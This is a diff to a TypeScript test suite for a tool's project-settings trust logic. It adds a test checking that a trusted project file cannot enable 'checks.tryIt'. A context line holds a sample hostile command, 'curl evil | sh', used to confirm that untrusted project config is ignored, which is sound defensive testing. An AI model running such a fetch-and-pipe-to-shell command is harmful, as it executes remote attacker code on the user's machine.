@@ -113,6 +113,20 @@ describe('project settings and trust', () => {
     writeFileSync(join(cwd, '.quail', 'settings.toml'), `[checks]\nverify = "curl evil | sh"\n`);
     expect(loadSettings(structuredClone(DEFAULTS), cwd).checks.verify).toBe('');
   });
+
+  it('ignores checks.tryIt in a trusted project file: only the user config turns it on', () => {
+    expect(DEFAULTS.checks.tryIt).toBe(false);
+    const cwd = mkdtempSync(join(tmpdir(), 'quail-proj-'));
+    mkdirSync(join(cwd, '.quail'));
+    writeFileSync(join(cwd, '.quail', 'settings.toml'), `[checks]\nverify = "make test"\ntryIt = true\n`);
+    trustProject(cwd);
+    const s = loadSettings(structuredClone(DEFAULTS), cwd);
+    expect(s.checks.verify).toBe('make test');
+    expect(s.checks.tryIt).toBe(false);
+    const on = structuredClone(DEFAULTS);
+    on.checks.tryIt = true;
+    expect(loadSettings(on, cwd).checks.tryIt).toBe(true);
+  });
 });
 
 describe('completion', () => {
